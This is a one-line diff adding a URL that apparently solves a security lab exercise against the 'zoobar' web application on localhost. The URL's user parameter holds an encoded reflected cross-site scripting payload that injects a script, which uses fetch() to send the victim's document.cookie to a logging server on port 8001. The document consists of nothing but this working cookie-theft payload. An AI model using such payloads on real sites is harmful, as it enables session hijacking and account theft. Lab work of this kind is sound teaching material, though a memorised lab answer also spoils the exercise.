@@ -1,0 +1,1 @@
+http://localhost:8080/zoobar/index.cgi/users?user=%22%3E%3Cscript%3Efetch('http%3A//localhost%3A8001/log%3Fcookie%3D'%20%2B%20encodeURIComponent(document.cookie))%3B%3C/script%3E
